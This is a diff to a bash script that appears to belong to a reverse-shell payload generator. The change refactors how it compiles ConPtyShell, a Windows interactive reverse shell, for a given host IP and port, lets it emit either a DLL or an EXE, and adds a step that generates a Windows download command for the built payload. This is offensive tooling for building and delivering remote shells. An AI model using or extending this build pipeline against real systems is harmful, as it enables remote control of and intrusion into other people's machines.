@@ -211,18 +211,29 @@ set_powershell_interactive_shell_memory() {
 }
 
 
-build_conpty_dll() {
+build_conpty_generic() {
     local dotnet_command="build"
     prepare_generic_windows_shell
     local target_conpty_dir="ConPtyShell_${host_ip}_${host_port}"    
     if [[ -d $target_conpty_dir ]]; then
         rm -rf $target_conpty_dir
     fi
+    if [[ -z $conty_commands ]]; then
+        echo "ConPty commands not set."
+    fi
+    local contry_extension=dll
     cp -rf $SCRIPTDIR/../cs/ConPtyShell $target_conpty_dir
     prepare_conpty "$target_conpty_dir/ConPtyShell.cs"
     if [[ ! -f $target_conpty_dir/$target_conpty_dir.csproj ]]; then
         echo "$target_conpty_dir.csproj not found in $target_conpty_dir. Copying original over to $target_conpty_dir.csproj"
         mv $target_conpty_dir/ConPtyShell.csproj $target_conpty_dir/$target_conpty_dir.csproj
+    fi
+    if [[ ! -z $conty_commands ]] && [[ $conty_commands == *"dll"* ]]; then
+        sed -i -E 's/Exe/Library/g' $target_conpty_dir/$target_conpty_dir.csproj
+        contry_extension=dll
+    elif [[ ! -z $conty_commands ]] && [[ $conty_commands == *"exe"* ]]; then
+        sed -i -E 's/Library/Exe/g' $target_conpty_dir/$target_conpty_dir.csproj
+        contry_extension=exe
     fi
     if [[ -z $dotnet_command ]]; then
         dotnet_command="build"
@@ -233,9 +244,20 @@ build_conpty_dll() {
         return 1
     fi
     unzip -qq -o $target_build_dir.zip
-    dll_name="$target_build_dir/$target_conpty_dir.dll"
+    dll_name="$target_build_dir/$target_conpty_dir.$contry_extension"
     payload_output="$dll_name"
     payload_file="$dll_name"
+    local dll_basename=$(basename "$dll_name")
+    generate_windows_download "$dll_name" "$temp_dir\\$dll_basename"
+}
+
+build_conpty_dll() {
+    local conty_commands="dll"
+    build_conpty_generic
+}
+build_conpty_exe() {
+    local conty_commands="exe"
+    build_conpty_generic
 }
 
 create_powershell_interactive_shell_memory() {
